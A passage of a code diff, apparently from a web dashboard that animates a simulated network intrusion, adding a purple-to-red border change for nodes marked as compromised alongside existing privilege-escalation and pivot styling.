-                    // SSH node gets a yellow glow during privesc, stays red if already compromised
                     const el = document.getElementById('node-' + act.to);
                     if (!el.classList.contains('compromised')) {
                         el.classList.add('privesced');
@@ -607,7 +651,8 @@
                     inner.className = inner.className
                         .replace('border-gray-700','neon-border-red')
                         .replace('neon-border-cyan','neon-border-red')
-                        .replace('neon-border-yellow','neon-border-red');
+                        .replace('neon-border-yellow','neon-border-red')
+                        .replace('neon-border-purple','neon-border-red');
                 } else if (act.type === 'pivot') {
                     const el = document.getElementById('node-' + act.target);
                     if (!el.classList.contains('compromised')) {
